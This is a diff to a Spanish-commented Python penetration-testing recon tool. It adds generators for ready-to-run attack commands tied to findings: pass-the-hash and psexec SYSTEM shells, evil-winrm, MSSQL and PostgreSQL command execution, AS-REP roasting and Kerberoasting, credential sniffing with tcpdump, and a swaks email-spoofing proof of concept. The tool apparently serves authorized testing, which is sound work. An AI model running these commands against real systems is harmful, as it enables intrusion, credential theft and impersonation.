@@ -143,6 +143,7 @@ import concurrent.futures
 import html
 import ipaddress
 import json
+import math
 import os
 import re
 import shlex
@@ -160,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.9.0"
+__version__ = "2.10.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1208,6 +1209,61 @@ def _env_pw_note(var, pw):
     if not pw:
         return ""
     return f"  ({var}={pw})" if SHOW_SECRETS else f"  ({var}=***)"
+
+
+def _loot_reuse_cmd(user, secret, ip, is_hash=False, note="credencial saqueada"):
+    """Comando CONCRETO para reutilizar una credencial/hash SAQUEADO (SAM/LSA/LSASS/apps de
+    _dump_sam_lsa). Es el paso que quick_wins debe enseñar JUNTO al hallazgo: ese footprint es el
+    de SMB con admin y su pool combinado arranca con RID cycling / bloodhound / GetNPUsers, pasos
+    que no tienen NADA que ver con 'usa esta credencial'. palantir ya la reprueba sola vía el pool;
+    esto es el comando a mano. bare = usuario sin 'DOMINIO\\' (nxc infiere el dominio del objetivo;
+    con el prefijo literal el login falla). Respeta --hide-secrets. Puro → testeable sin red."""
+    bare = re.split(r"[\\/]", user or "")[-1] or "USER"
+    if is_hash:
+        hv = shlex.quote(secret) if (SHOW_SECRETS and secret) else "***"
+        return (f"nxc smb {ip} -u {shlex.quote(bare)} -H {hv} --continue-on-success"
+                f"   # {note}: pass-the-hash aquí y en el rango (añade -d DOMINIO, o --local-auth si es cuenta local)")
+    return (f"nxc smb {ip} -u {shlex.quote(bare)} -p {_sec_disp(secret)} --continue-on-success"
+            f"   # {note}: reutilízala aquí y en el rango (añade -d DOMINIO, o --local-auth si es cuenta local)")
+
+
+def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None):
+    """Comando CONCRETO para USAR una credencial VÁLIDA ya confirmada, según el protocolo `np`.
+    Es el paso que quick_wins debe enseñar junto al hallazgo 'credencial válida/aportada/del
+    spray', en vez de los primeros-N del pool (que mezclan pasos de otros hallazgos). Respeta
+    --hide-secrets vía _sec_disp/_url_sec. Puro → testeable sin red."""
+    u = user or "USER"
+    uq = shlex.quote(u)
+    sec = _sec_disp(secret, is_hash=is_hash)        # para '-p' / '-H' con máscara
+    hv = (shlex.quote(secret) if (SHOW_SECRETS and secret) else "***")
+    np = (np or "").lower()
+    if np == "winrm":
+        auth = f"-H {hv}" if is_hash else f"-p {sec}"
+        return f"evil-winrm -i {ip} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
+    if np == "smb":
+        if is_hash:
+            return f"impacket-psexec -hashes :{hv} {uq}@{ip}   # shell SYSTEM si la cuenta es admin local (si no, wmiexec/smbexec o enum con nxc)"
+        return f"impacket-psexec {uq}:{_url_sec(secret)}@{ip}   # shell SYSTEM si es admin local; si no, 'nxc smb {ip} -u {u} -p … --shares --users'"
+    if np == "ssh":
+        return f"ssh {u}@{ip}" + (f" -p {port}" if port and port != 22 else "") + "   # sesión SSH con la credencial confirmada → enumera privesc (sudo -l/SUID)"
+    if np == "rdp":
+        return f"xfreerdp /u:{uq} /p:{sec} /v:{ip}" + (f":{port}" if port and port != 3389 else "") + " +clipboard /cert:ignore   # escritorio remoto con la credencial confirmada"
+    if np == "ftp":
+        return f"ftp {ip}" + (f" {port}" if port and port != 21 else "") + f"   # login {u}: revisa/descarga ficheros (get), y prueba subida (put) si el server lo permite"
+    if np == "mssql":
+        return f"impacket-mssqlclient {uq}:{_url_sec(secret)}@{ip}" + (f" -port {port}" if port and port != 1433 else "") + "   # -> enable_xp_cmdshell; xp_cmdshell 'whoami' (RCE si eres sysadmin)"
+    if np == "mysql":
+        return f"mysql -h {ip}" + (f" -P {port}" if port and port != 3306 else "") + f" -u {uq} -p   # SHOW DATABASES; según secure_file_priv: LOAD_FILE()/INTO OUTFILE"
+    if np in ("postgres", "postgresql"):
+        return f"psql 'host={ip} user={u}" + (f" port={port}" if port and port != 5432 else "") + "'   # \\l lista bases; si eres superuser: COPY ... FROM PROGRAM → RCE"
+    if np == "ldap":
+        auth = f"-H {hv}" if is_hash else f"-p {sec}"
+        return f"nxc ldap {ip} -u {uq} {auth} --bloodhound -c All   # recoge BloodHound con la credencial para mapear caminos a DA"
+    if np in ("vnc", "telnet", "rlogin"):
+        return f"{'vncviewer' if np == 'vnc' else np} {ip}" + (f" {port}" if port else "") + "   # conecta con la credencial confirmada"
+    # genérico (protocolo sin forma dedicada): deja claro el par y el servicio
+    auth = f"-H {hv}" if is_hash else f"-p {sec}"
+    return f"nxc {np} {ip} -u {uq} {auth} --continue-on-success   # credencial confirmada: úsala/enumera por {np.upper()}"
 
 
 def _mask_out(text, secret):
@@ -2283,6 +2339,12 @@ def classify(p):
         return "x11"
     if n == "git" or port == 9418:
         return "gitdaemon"
+    if n in ("cassandra", "cql") or port in (9042, 9160):
+        return "cassandra"   # 9042 CQL nativo, 9160 Thrift (legacy)
+    if n == "distccd" or port == 3632:
+        return "distcc"
+    if n == "sip" or port in (5060, 5061):
+        return "sip"
     # Fallback por banner: nmap dejó el puerto como 'unknown' (p. ej. un ProFTPD en 30021, un
     # puerto no estándar) pero el saludo del servicio lo delata → así corre su footprint y sus
     # credenciales por defecto en vez de ignorarlo.
@@ -2400,12 +2462,15 @@ def fp_ftp(ip, ports, services, host, deep):
                 # A#4: cruza el banner de bienvenida (ProFTPD/vsftpd/CoreFTP…) con _VERSION_CVES
                 for _hit in _banner_cves(welcome):
                     res["findings"].append((_hit["severity"],
-                        f"FTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']})"))
+                        f"FTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']}){_hit['cvss']}"))
                     res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
                 for ln in listing:                # botín en el listado anónimo
                     name = ln.split()[-1] if ln.split() else ""
                     if name not in (".", "..") and _SMB_LOOT_RE.search(name):
-                        res["findings"].append(("alta", f"FTP {port}: fichero interesante — {name}"))
+                        _ftpf_f = f"FTP {port}: fichero interesante — {name}"
+                        res["findings"].append(("alta", _ftpf_f))
+                        _attach_cmd(res, _ftpf_f, [
+                            f"wget 'ftp://anonymous:anonymous@{ip}:{port}/{name}' && cat {shlex.quote(name)}   # descarga y lee este fichero interesante"])
                 res["next"] += [
                     f"wget -m --no-passive ftp://anonymous:anonymous@{ip}:{port}   # espejo recursivo",
                     f"ftp {ip} {port}  →  'put testupload.txt'   # ¿se puede escribir?",
@@ -3197,8 +3262,12 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
     users = [u for u in _all_sidusers if not u.endswith("$")]
     if users:
         uniq = sorted(set(users))
-        res["findings"].append(("alta", f"AD: {len(uniq)} usuarios por RID cycling: "
-                                        f"{', '.join(uniq[:15])}" + (" …" if len(uniq) > 15 else "")))
+        _rid_f = (f"AD: {len(uniq)} usuarios por RID cycling: "
+                                        f"{', '.join(uniq[:15])}" + (" …" if len(uniq) > 15 else ""))
+        res["findings"].append(("alta", _rid_f))
+        _attach_cmd(res, _rid_f, [
+            f"{_impacket_suggest_bin('GetNPUsers')} <DOMINIO>/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}"
+            "   # AS-REP roast de los usuarios sacados por RID cycling (sin preauth → hash crackeable); o password spraying con --safe"])
         if base:
             try:
                 _merge_write_ad_users(base, uniq)
@@ -3245,6 +3314,8 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
     # equivalente en fp_ldap. Placeholders DOMINIO/USER:PASS: se rellenan solos si se confirman.
     res["next"].append(f"{_impacket_suggest_bin('GetNPUsers')} DOMINIO/USER:PASS -request -dc-ip {ip} -outputfile asrep.txt   # AS-REP roast (con credenciales válidas)")
     res["next"].append(f"{_impacket_suggest_bin('GetUserSPNs')} DOMINIO/USER:PASS -request -dc-ip {ip} -outputfile kerb.txt   # Kerberoast (con credenciales válidas)")
+    res["next"].append(f"ldapsearch -x -H ldap://{ip} -b 'DC=DOMINIO,DC=LOCAL' \"{_KERBEROAST_LDAP_FILTER}\" "
+                       "sAMAccountName servicePrincipalName   # enum MANUAL de cuentas roasteables (excluye gMSA/sMSA/equipos: no crackeables)")
 
 
 # Spidering de shares SMB legibles (solo lectura): localiza ficheros jugosos que el
@@ -3326,12 +3397,15 @@ def _smb_spider(res, ip, share, user):
           note=f"listar en recursivo el share '{share}' (solo lectura) para localizar ficheros jugosos")
     auth_s = "-N" if user == "" else f"-U {user}%"
     for f in _interesting_files(out):
-        res["findings"].append(("alta", f"SMB '{share}': fichero interesante — {f}"))
+        _smbf_f = f"SMB '{share}': fichero interesante — {f}"
+        res["findings"].append(("alta", _smbf_f))
         local = f.rsplit("\\", 1)[-1]                  # nombre local limpio (sin la ruta remota)
         # f viene del listado del propio objetivo: se cita con shlex.quote (no comillas a
         # mano) antes de ir a un comando que el operador va a copiar/pegar en su shell.
         inner = f'get "{f}" "{local}"'
-        res["next"].append(f"smbclient //{ip}/{share} {auth_s} -c {shlex.quote(inner)}   # descargar")
+        _smbf_cmd = f"smbclient //{ip}/{share} {auth_s} -c {shlex.quote(inner)}   # descargar"
+        res["next"].append(_smbf_cmd)
+        _attach_cmd(res, _smbf_f, [_smbf_cmd])
 
 
 # Regex de secretos para el spidering de CONTENIDO (nxc --spider --content), cuando no se
@@ -3379,7 +3453,11 @@ def _nxc_spider(res, nxc, ip, auth_args, shown_auth, shares, pattern=None):
               bool(hits), out,
               note=f"spidering de CONTENIDO del share '{share}': busca secretos DENTRO de los ficheros (no solo por nombre)")
         for h in hits:
-            res["findings"].append(("alta", f"SMB spider '{share}': coincidencia de secreto en {h}"))
+            _spiderhit_f = f"SMB spider '{share}': coincidencia de secreto en {h}"
+            res["findings"].append(("alta", _spiderhit_f))
+            _attach_cmd(res, _spiderhit_f, [
+                f"{nxc} smb {ip} {shown_auth} --share {shlex.quote(share)} --get-file {shlex.quote(h)} loot_secret.txt && cat loot_secret.txt"
+                "   # descarga el fichero donde saltó el secreto y léelo entero"])
 
 
 def _is_samba(ports):
@@ -3436,7 +3514,11 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             # solo y ya está en el hallazgo. El RID cycling de verdad aporta algo cuando
             # 'enumdomusers' NO devuelve nada (p. ej. ese subcomando bloqueado pero el resto de la
             # sesión nula sí responde) — ver el 'else' de abajo.
-            res["findings"].append(("alta", f"Usuarios por RPC null-session: {', '.join(users[:15])}"))
+            _rpcu_f = f"Usuarios por RPC null-session: {', '.join(users[:15])}"
+            res["findings"].append(("alta", _rpcu_f))
+            _attach_cmd(res, _rpcu_f, [
+                f"{_impacket_suggest_bin('GetNPUsers')} <DOMINIO>/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}"
+                "   # AS-REP roast de los usuarios enumerados (sin preauth → hash crackeable); o úsalos para password spraying con --safe"])
             # BUG real (operador: "los users que ha sacado no los ha guardado en ningún .txt") —
             # a diferencia de kerbrute/_smb_ad_enum (que sí vuelcan a <base>/ad_users.txt), esta
             # lista de 'enumdomusers' por sesión nula se quedaba SOLO en el hallazgo, nunca en
@@ -3479,7 +3561,11 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 # No cuentes como "login válido vía Administrator" lo que en realidad es guest-mapping
                 # (map to guest = Bad User): nxc marca (Guest) a una credencial REAL desviada a guest.
                 # Para 'guest' el (Guest) es el resultado esperado y SÍ se reporta.
-                res["findings"].append(("alta", f"SMB: login válido vía {lbl} (contraseña vacía aceptada)"))
+                _emptylogin_f = f"SMB: login válido vía {lbl} (contraseña vacía aceptada)"
+                res["findings"].append(("alta", _emptylogin_f))
+                _attach_cmd(res, _emptylogin_f, [
+                    f"nxc smb {ip} -u {shlex.quote(user or 'USER')} -p '' --shares --users --rid-brute"
+                    "   # identidad con contraseña vacía: enumera shares, usuarios del dominio y RIDs"])
             if re.search(r"\bREAD\b", out):
                 anon_readable = True
                 res["findings"].append(("alta", f"SMB: al menos un share legible (READ) vía {lbl}"))
@@ -3771,7 +3857,13 @@ def fp_nfs(ip, ports, services, host, deep):
         exports = [l for l in out.splitlines()[1:] if l.strip()]
         export_paths = [l.split()[0] for l in exports if l.split() and l.split()[0].startswith("/")]
         for e in exports:
-            res["findings"].append(("alta", f"NFS export: {e.strip()}"))
+            _nfsexp_f = f"NFS export: {e.strip()}"
+            res["findings"].append(("alta", _nfsexp_f))
+            _ep = e.split()[0] if e.split() else ""
+            if _ep.startswith("/"):
+                _sl = shlex.quote("/tmp/nfs" + re.sub(r"[^A-Za-z0-9_-]", "_", _ep))
+                _attach_cmd(res, _nfsexp_f, [
+                    f"mkdir -p {_sl} && sudo mount -o nolock -t nfs {ip}:{shlex.quote(_ep)} {_sl} && ls -laR {_sl}   # monta y lee este export"])
         for ep in export_paths:
             # ep viene del objetivo (showmount) — se cita con shlex.quote antes de ir a un
             # comando que el operador va a copiar/pegar: un export malicioso con ';'/backticks
@@ -3799,23 +3891,48 @@ def fp_nfs(ip, ports, services, host, deep):
         for perms, share in re.findall(r"\b(rw-|r--)\s+\S+\s+(/\S+)", out):
             if perms == "rw-":
                 res["findings"].append(("alta", f"NFS export ESCRIBIBLE (rw): {share}"))
+    _rpc_nse_all = []
     for lbl, txt in _nse_for(services, host, ("nfs", "rpcinfo")):
+        _rpc_nse_all.append(txt or "")
         _step(res, f"nmap {lbl}", True, txt, note="exports y servicios RPC que ya enumeró nmap")
         # A#24 nfs-ls parser: ficheros sensibles DENTRO de los exports SIN montar, + UID/GID
         if "nfs-ls" in lbl.lower() or re.search(r"\d+\s+\d+\s+\d+\s+", txt):
             _nfs_hits = _nfs_sensitive_files_from_ls(txt)
             if _nfs_hits:
                 _top = _nfs_hits[:8]
-                res["findings"].append(("alta",
-                    f"NFS nfs-ls: {len(_nfs_hits)} fichero(s) sensibles SIN MONTAR — "
-                    + "; ".join(f"{h['name']} (UID={h['uid']}, {', '.join(h['reasons'])})" for h in _top)))
+                _nfsls_f = (f"NFS nfs-ls: {len(_nfs_hits)} fichero(s) sensibles SIN MONTAR — "
+                    + "; ".join(f"{h['name']} (UID={h['uid']}, {', '.join(h['reasons'])})" for h in _top))
+                res["findings"].append(("alta", _nfsls_f))
                 # UIDs no-triviales → recomendación "crea user local con UID X"
                 _uids = sorted({h['uid'] for h in _top if h['uid'] not in (0,)})
                 if _uids:
                     _u0 = _uids[0]
-                    res["next"].append(
+                    _nfsls_cmd = (
                         f"sudo useradd -u {_u0} -m nfsreader && sudo -u nfsreader cat <fichero>   "
                         f"# UID={_u0} es el dueño; crea un user local con ese UID y nfs mapeará permisos (no_root_squash necesario para UID=0)")
+                    res["next"].append(_nfsls_cmd)
+                    _attach_cmd(res, _nfsls_f, [_nfsls_cmd])
+    # L2: NIS/ypserv anunciado por rpcbind en la salida rpcinfo que ya recogió nmap. Si está,
+    # adivinar el nombre de dominio NIS vuelca los mapas passwd/shadow.byname sin autenticar.
+    _nis = _nis_from_rpcinfo("\n".join(_rpc_nse_all))
+    if _nis:
+        res["findings"].append(_nis)
+        res["next"] += _nis_recon_cmds(ip)
+    # L4: showmount -e solo lista exports NFSv3 (vía mountd/rpcbind). Añade -d/-a (dirs y clientes
+    # montados AHORA — delata hosts del scope) y, si no salió ningún export pero 2049 escucha, el
+    # camino NFSv4: no usa rpcbind, expone un ÚNICO pseudo-árbol en '/' que se explora montándolo.
+    _nfs_ports = {p.get("port") for p in ports if isinstance(p, dict)}
+    if have("showmount"):
+        res["next"].append(f"showmount -d {ip}   # directorios exportados/montados ahora (NFSv3)")
+        res["next"].append(f"showmount -a {ip}   # pares cliente:directorio montados ahora (NFSv3) — delata hosts del scope")
+    if not export_paths and 2049 in _nfs_ports:
+        res["findings"].append(("info",
+            "NFS: sin exports NFSv3 visibles (showmount/mountd) pero 2049 escucha — posible NFSv4 "
+            "(un solo pseudo-árbol en '/', no usa rpcbind)"))
+        res["next"].append(
+            f"sudo mkdir -p /mnt/nfs4 && sudo mount -t nfs4 -o sec=sys {ip}:/ /mnt/nfs4 && ls -laR /mnt/nfs4   "
+            "# NFSv4: monta el pseudo-root y explora. OJO idmap: NFSv4 mapea por user@dominio (idmapd) — "
+            "sin el MISMO dominio idmap los ficheros salen como 'nobody' (revisa /etc/idmapd.conf)")
     return res
 
 
@@ -3894,7 +4011,11 @@ def _dns_axfr_against(res, dom, server, domains):
     for zname, zrecs in zones_ok:
         res["findings"].append(("alta", f"¡AXFR permitido en {zname} (vía {server})! ({len(zrecs)} registros volcados)"))
         for tv in _dns_txt_values(zrecs):
-            res["findings"].append(("alta", f"TXT en {zname} (vía {server}): {tv}   # posible flag/secreto en un registro DNS"))
+            _txt_f = f"TXT en {zname} (vía {server}): {tv}   # posible flag/secreto en un registro DNS"
+            res["findings"].append(("alta", _txt_f))
+            _attach_cmd(res, _txt_f, [
+                f"echo {shlex.quote(tv)} | base64 -d 2>/dev/null ; echo {shlex.quote(tv)}"
+                "   # el valor del TXT ya está arriba: si parece base64/hex decodifícalo; si es credencial/flag, úsalo directamente"])
     return bool(zones_ok)
 
 
@@ -3986,10 +4107,12 @@ def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
                 _spf = _parse_spf_record(tv)
                 _internal = _spf_internal_ips(_spf["ip4"])
                 if _internal:
-                    res["findings"].append(("alta",
-                        f"SPF de {dom} LEAKA IPs internas (RFC1918/CGNAT) — {', '.join(_internal)} — in-scope lateral desde tu posición"))
-                    res["next"].append(
+                    _spf_f = (f"SPF de {dom} LEAKA IPs internas (RFC1918/CGNAT) — {', '.join(_internal)} — in-scope lateral desde tu posición")
+                    res["findings"].append(("alta", _spf_f))
+                    _spf_cmd = (
                         f"nmap -sC -sV -p- {_internal[0].split('/')[0]}   # escanear la IP interna leaked en el SPF")
+                    res["next"].append(_spf_cmd)
+                    _attach_cmd(res, _spf_f, [_spf_cmd])
                 _provs = _txt_providers(_spf["includes"])
                 _named = [f"{inc}→{name}" for inc, name in _provs if name]
                 if _named:
@@ -4008,6 +4131,21 @@ def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
             res["findings"].append(("info",
                 f"MX de {dom}: {_cls['kind']} — " + ", ".join(h for h, _ in _cls['providers'])))
             res["next"] += _mail_stack_tips(_cls)
+        # W10 DMARC (spoofability): _dmarc.<dom> TXT → p=none o ausente = dominio SPOOFEABLE (sin
+        # política anti-suplantación efectiva). Solo LECTURA de un TXT; la PoC (swaks) es sugerencia.
+        rc4, out4 = run_capture(["dig", f"_dmarc.{dom}", "TXT", "+short"], timeout=15)
+        _dmarc_txt = " ".join(l.strip().strip('"') for l in (out4 or "").splitlines()
+                              if l.strip() and not l.lstrip().startswith(";"))
+        _step(res, f"dig _dmarc.{dom} TXT +short", bool(_dmarc_txt), out4 or "(sin registro DMARC)",
+              note="política DMARC — p=none o ausente deja el dominio spoofeable (phishing con remitente del propio cliente)")
+        _dv = _dmarc_verdict(_dmarc_txt)
+        if _dv:
+            res["findings"].append((_dv[0], f"{dom}: {_dv[1]}"))
+            if _dv[0] == "media":   # spoofeable → PoC swaks CONCRETA con el MX real si lo tenemos
+                _mx_srv = _mxh[0] if _mxh else f"mail.{dom}"
+                res["next"].append(
+                    f"swaks --to victima@{dom} --from ceo@{dom} --server {_mx_srv} --header 'Subject: aviso' "
+                    f"--body 'PoC DMARC autorizada'   # {dom} spoofeable: envía correo como el propio dominio (autorizado)")
         any_axfr = False
         for ns in nss:
             if _dns_axfr_against(res, dom, ns, domains):
@@ -4310,7 +4448,7 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
             _ehlo_banner = "\n".join(body) + "\n" + " ".join(srv.esmtp_features or [])
             for _hit in _banner_cves(_ehlo_banner):
                 res["findings"].append((_hit["severity"],
-                    f"SMTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']})"))
+                    f"SMTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']}){_hit['cvss']}"))
                 res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
             try:
                 srv.quit()
@@ -4421,8 +4559,11 @@ def fp_imap_pop3(ip, ports, services, host, deep):
         except (OSError, AttributeError):
             pass
     if _mail_caps.get("auth_plain") and not _mail_caps.get("starttls"):
-        res["findings"].append(("alta",
-            f"Mail {ip}: AUTH=PLAIN SIN STARTTLS/STLS anunciado — las credenciales viajan EN CLARO (sniffables)"))
+        _mailpt_f = (f"Mail {ip}: AUTH=PLAIN SIN STARTTLS/STLS anunciado — las credenciales viajan EN CLARO (sniffables)")
+        res["findings"].append(("alta", _mailpt_f))
+        _attach_cmd(res, _mailpt_f, [
+            f"sudo tcpdump -i <iface> -A -s0 'host {ip} and (port 143 or port 110 or port 25)'"
+            f"   # AUTH PLAIN sin TLS: en un MITM captura las credenciales en claro (o ettercap/responder); también 'nc {ip} 143' → a LOGIN user pass"])
     if _mail_caps.get("login_disabled"):
         res["findings"].append(("info",
             f"Mail {ip}: LOGINDISABLED anunciado en claro — para autenticar hay que negociar STLS/STARTTLS primero (o usar el puerto SSL implícito)"))
@@ -4461,7 +4602,11 @@ def _snmp_walk_juicy(res, ip, comm):
         vb = [l for l in o2.splitlines() if "=" in l]
         _step(res, f"snmpwalk -v2c -c {comm} {ip} {oid}", bool(vb), o2, note=desc)
         if "parámetros" in desc and re.search(r"(?i)(pass|pwd|secret|\s-p\s|/user:)", o2):
-            res["findings"].append(("alta", f"SNMP: posibles credenciales en los parámetros de procesos (community '{comm}', OID …25.4.2.1.5)"))
+            _spc_f = f"SNMP: posibles credenciales en los parámetros de procesos (community '{comm}', OID …25.4.2.1.5)"
+            res["findings"].append(("alta", _spc_f))
+            _attach_cmd(res, _spc_f, [
+                f"snmpbulkwalk -v2c -c {comm} {ip} 1.3.6.1.2.1.25.4.2.1.5 | grep -iE 'pass|pwd|secret| -p |/user:|/P:'"
+                "   # lee los argumentos completos de los procesos: a veces traen user/pass en claro en la línea de comandos"])
 
 
 def _snmp_find_community(res, ip, deep=True):
@@ -4490,7 +4635,10 @@ def _snmp_find_community(res, ip, deep=True):
           note="'public' no respondió → fuerza bruta de community con la wordlist (manda toda por UDP a la vez)")
     comms = [c for c in dict.fromkeys(_ONESIXTYONE_RE.findall(out)) if c]
     if len(comms) > 1:
-        res["findings"].append(("alta", f"SNMP: varias communities válidas por fuerza bruta: {', '.join(comms)}"))
+        _comms_f = f"SNMP: varias communities válidas por fuerza bruta: {', '.join(comms)}"
+        res["findings"].append(("alta", _comms_f))
+        _attach_cmd(res, _comms_f, [
+            f"snmpbulkwalk -v2c -c {comms[0]} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # vuelca el árbol con la community buena y busca secretos"])
     return comms[0] if comms else None
 
 
@@ -4513,9 +4661,12 @@ def fp_snmp(ip, ports, services, host, deep):
             res["findings"].append(("media",
                 f"SNMP sysContact / email(s) leaked: {', '.join(_loot['emails'][:5])}"))
         if _loot["users"]:
-            res["findings"].append(("alta",
-                f"SNMP LanMgr users (OID 1.3.6.1.4.1.77.1.2.25): {len(_loot['users'])} cuenta(s) — "
-                f"{', '.join(_loot['users'][:10])}" + (" …" if len(_loot['users']) > 10 else "")))
+            _lm_f = (f"SNMP LanMgr users (OID 1.3.6.1.4.1.77.1.2.25): {len(_loot['users'])} cuenta(s) — "
+                f"{', '.join(_loot['users'][:10])}" + (" …" if len(_loot['users']) > 10 else ""))
+            res["findings"].append(("alta", _lm_f))
+            _attach_cmd(res, _lm_f, [
+                f"nxc smb {ip} -u {shlex.quote(_loot['users'][0])} -p '<pass>' --continue-on-success"
+                "   # usuarios reales enumerados por SNMP: úsalos para password spraying (--safe) o AS-REP roast si hay DC"])
         # A#6 unified identity pool: users + emails → ad_users.txt
         try:
             _base = Path(_commands_log() or ".").parent if _commands_log() else None
@@ -4528,7 +4679,7 @@ def fp_snmp(ip, ports, services, host, deep):
         for _sw in _loot["software"][:30]:
             for _hit in _banner_cves(_sw):
                 res["findings"].append((_hit["severity"],
-                    f"SNMP software: {_sw} — {_hit['desc']} ({_hit['cve']})"))
+                    f"SNMP software: {_sw} — {_hit['desc']} ({_hit['cve']}){_hit['cvss']}"))
                 res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']} para {_sw}")
     else:
         res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip}   # no se encontró community (prueba otra con --snmp-wordlist)")
@@ -4620,11 +4771,15 @@ def fp_tftp(ip, ports, services, host, deep):
     _step(res, shlex.join(cmd), bool(found), out,
           note="tftp-enum: nombres de fichero comunes (routers/PXE/VoIP) + 'A.B.C.X-confg' de Cisco — TFTP no tiene listado de directorio")
     if found:
-        res["findings"].append(("alta",
-            f"TFTP: {len(found)} fichero(s) encontrado(s) por nombre común — " +
-            ", ".join(found[:10]) + (" …" if len(found) > 10 else "")))
+        _tftp_f = (f"TFTP: {len(found)} fichero(s) encontrado(s) por nombre común — " +
+            ", ".join(found[:10]) + (" …" if len(found) > 10 else ""))
+        res["findings"].append(("alta", _tftp_f))
+        _tftp_cmds = []
         for f in found[:10]:
-            res["next"].append(f"tftp {ip} -c get {f}")
+            _c = f"tftp {ip} -c get {f}"
+            res["next"].append(_c)
+            _tftp_cmds.append(_c)
+        _attach_cmd(res, _tftp_f, _tftp_cmds[:3])
     else:
         res["next"].append(
             f"tftp {ip} -c get <fichero>   # tftp-enum no encontró nada por nombre común; sin un nombre conocido hay poco más que leer a ciegas")
@@ -4696,8 +4851,12 @@ def fp_ldap(ip, ports, services, host, deep, base=None):
                     _step(res, f"{nxc} ldap {ip} -u '{user}' -p '' --groups \"{_hvg}\"", bool(_gmembers), gout,
                           note=f"membresía de '{_hvg}' por LDAP anónimo (quién manda en el dominio sin credenciales)")
                     if _gmembers:
-                        res["findings"].append(("alta", f"AD (anónimo): miembros de '{_hvg}' legibles sin credenciales — "
-                                                + ", ".join(_gmembers[:15]) + (" …" if len(_gmembers) > 15 else "")))
+                        _hvg_f = (f"AD (anónimo): miembros de '{_hvg}' legibles sin credenciales — "
+                                                + ", ".join(_gmembers[:15]) + (" …" if len(_gmembers) > 15 else ""))
+                        res["findings"].append(("alta", _hvg_f))
+                        _attach_cmd(res, _hvg_f, [
+                            f"{_impacket_suggest_bin('GetNPUsers')} <DOMINIO>/{shlex.quote(_gmembers[0])} -no-pass -dc-ip {ip}"
+                            f"   # objetivo de alto valor (miembro de {_hvg}): AS-REP roast si no pide preauth; si no, password spraying con --safe"])
                 # get-desc-users: módulo nxc dedicado a buscar contraseñas en el campo
                 # "description" de las cuentas (fallo de higiene clásico en AD: alguien
                 # apunta ahí la contraseña inicial/temporal). Antes solo quedaba como
@@ -4711,9 +4870,12 @@ def fp_ldap(ip, ports, services, host, deep, base=None):
                 _step(res, f"{nxc} ldap {ip} -u '{user}' -p '' -M get-desc-users", rc == 0, out,
                       note="busca contraseñas en el campo 'description' de las cuentas de usuario (fallo de higiene clásico en AD)")
                 if re.search(_SPIDER_SECRET_REGEX, out or "", re.I):
-                    res["findings"].append(("alta",
-                        "LDAP: la descripción de algún usuario podría contener una contraseña — "
-                        "revisa la salida cruda del paso 'get-desc-users'"))
+                    _ldesc_f = ("LDAP: la descripción de algún usuario podría contener una contraseña — "
+                        "revisa la salida cruda del paso 'get-desc-users'")
+                    res["findings"].append(("alta", _ldesc_f))
+                    _attach_cmd(res, _ldesc_f, [
+                        f"{nxc} ldap {ip} -u '{user}' -p '' -M get-desc-users | grep -iE 'pass|pwd|cred|clave'"
+                        "   # la contraseña suele estar LITERAL en el campo description; léela y pruébala"])
                 # MachineAccountQuota: atributo del dominio, normalmente legible por cualquier
                 # cuenta autenticada (y a veces por bind anónimo si el DC es laxo) — barato de
                 # comprobar ya que el anónimo demostró poder leer (--users trajo datos arriba).
@@ -4806,9 +4968,18 @@ def fp_ssh(ip, ports, services, host, deep):
     se prueban contraseñas (el blank-password por SSH casi nunca existe y un intento
     por cuenta ya es spraying); validar credenciales queda como paso manual."""
     res = _fp("ssh", "SSH", [p["port"] for p in ports])
+    _ssh_nse_all = []
     for lbl, txt in _nse_for(services, host, ("ssh",)):
+        _ssh_nse_all.append(txt or "")
         _step(res, f"nmap {lbl}", True, txt,
               note="algoritmos, métodos de autenticación y hostkeys que ya sacó nmap")
+    # L1: de la salida ssh2-enum-algos (que ya se recogió arriba) marca Terrapin (CVE-2023-48795)
+    # y cifrados CBC / MACs / host-keys / KEX débiles. Solo LECTURA de texto ya capturado.
+    _ssh_algo = _ssh_algo_findings("\n".join(_ssh_nse_all))
+    for _asev, _atxt in _ssh_algo:
+        res["findings"].append((_asev, _atxt))
+    if _ssh_algo:
+        res["next"].append(f"ssh-audit {ip}   # auditoría completa de algoritmos SSH (confirma Terrapin/CBC/MACs/KEX débiles)")
     # A#4: cruza el banner SSH (OpenSSH_x.y) con _VERSION_CVES (p. ej. CVE-2018-15473 userenum).
     for p in ports:
         _ssh_banner = (p.get("banner") or p.get("product") or "") if isinstance(p, dict) else ""
@@ -4816,7 +4987,7 @@ def fp_ssh(ip, ports, services, host, deep):
             continue
         for _hit in _banner_cves(_ssh_banner):
             res["findings"].append((_hit["severity"],
-                f"SSH {p.get('port', '?')}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']})"))
+                f"SSH {p.get('port', '?')}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']}){_hit['cvss']}"))
             res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
     # Interpola el puerto DETECTADO (SSH en 2222 y similares es muy común en labs): antes las
     # sugerencias iban fijas a :22 y el operador tenía que corregirlas a mano (#43).
